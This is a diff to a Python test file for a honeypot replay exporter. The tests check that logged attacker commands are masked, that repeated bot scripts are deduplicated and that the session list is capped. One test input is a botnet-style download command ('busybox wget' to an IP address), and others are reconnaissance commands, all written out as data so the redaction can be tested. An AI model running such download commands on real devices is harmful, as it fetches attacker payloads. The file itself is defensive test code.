@@ -23,6 +23,26 @@ def test_mask_drops_what_is_not_an_address():
     assert live_export.mask("") == ""
 
 
+def test_public_command_shows_the_fake_shell_vocabulary():
+    # The Telnet login dance and the BusyBox applets are the honeypot's own
+    # words; showing their names is what the replay is for.
+    assert live_export.public_command("enable") == "enable"
+    assert live_export.public_command("system") == "system"
+    assert live_export.public_command("shell") == "shell"
+    assert live_export.public_command("cat /proc/mounts") == "cat [arguments withheld]"
+    assert live_export.public_command("find / -type f") == "find [arguments withheld]"
+
+
+def test_public_command_reads_a_command_by_its_applet_name():
+    # A bot that reaches an applet by path typed the same applet.
+    assert (
+        live_export.public_command("/bin/busybox wget http://198.51.100.9/x")
+        == "busybox [arguments withheld]"
+    )
+    assert live_export.public_command("/bin/sh") == "sh [arguments withheld]"
+    assert live_export.public_command("./x") == "[command withheld]"
+
+
 def test_iso_timestamp_from_millis():
     # 1_700_000_000_000 ms is 2023-11-14T22:13:20Z.
     assert live_export.iso_timestamp(1_700_000_000_000) == "2023-11-14T22:13:20Z"
@@ -126,7 +146,19 @@ def test_collect_session_drops_blank_commands(monkeypatch):
 
 
 def test_collect_sessions_returns_one_entry_per_busy_session(monkeypatch):
-    monkeypatch.setattr(live_export, "run_nrql", lambda *a, **k: _session_rows())
+    # Each session gets its own first command, so the picker sees two
+    # different attacks instead of one script twice.
+    import itertools
+
+    counter = itertools.count()
+    first_commands = ["uname -a", "id"]
+
+    def _rows_for(query, **_kwargs):
+        rows = _session_rows()
+        rows[0] = {**rows[0], "command": first_commands[next(counter) % 2]}
+        return rows
+
+    monkeypatch.setattr(live_export, "run_nrql", _rows_for)
     results = {
         "top_sessions": [
             {"facet": "01JBQ3ABCDEF", "commands": 9},
@@ -136,6 +168,18 @@ def test_collect_sessions_returns_one_entry_per_busy_session(monkeypatch):
     sessions = live_export.collect_sessions(_api(), results)
     assert len(sessions) == 2
     assert all(len(item["commands"]) == 4 for item in sessions)
+
+
+def test_collect_sessions_skips_a_repeated_script(monkeypatch):
+    # One bot running the same dropper script twice is one replay, not two.
+    monkeypatch.setattr(live_export, "run_nrql", lambda *a, **k: _session_rows())
+    results = {
+        "top_sessions": [
+            {"facet": "01JBQ3ABCDEF", "commands": 54},
+            {"facet": "01JBQ3GHJKMN", "commands": 54},
+        ]
+    }
+    assert len(live_export.collect_sessions(_api(), results)) == 1
 
 
 def test_collect_sessions_stops_at_the_first_short_session(monkeypatch):
@@ -153,8 +197,31 @@ def test_collect_sessions_stops_at_the_first_short_session(monkeypatch):
 
 
 def test_collect_sessions_caps_the_list(monkeypatch):
-    monkeypatch.setattr(live_export, "run_nrql", lambda *a, **k: _session_rows())
-    results = {"top_sessions": [{"facet": "01JBQ3ABCDEF", "commands": 9} for _ in range(8)]}
+    # Eight distinct sessions, one per facet; the picker still stops at five.
+    import itertools
+
+    counter = itertools.count()
+    first_commands = [
+        "uname -a",
+        "id",
+        "ps",
+        "ls",
+        "pwd",
+        "whoami",
+        "hostname",
+        "uptime",
+    ]
+
+    def _rows_for(query, **_kwargs):
+        rows = _session_rows()
+        rows[0] = {
+            **rows[0],
+            "command": first_commands[next(counter) % len(first_commands)],
+        }
+        return rows
+
+    monkeypatch.setattr(live_export, "run_nrql", _rows_for)
+    results = {"top_sessions": [{"facet": f"01JBQ3ABCDE{i}", "commands": 9} for i in range(8)]}
     sessions = live_export.collect_sessions(_api(), results)
     assert len(sessions) == live_export.REPLAY_SESSIONS
 
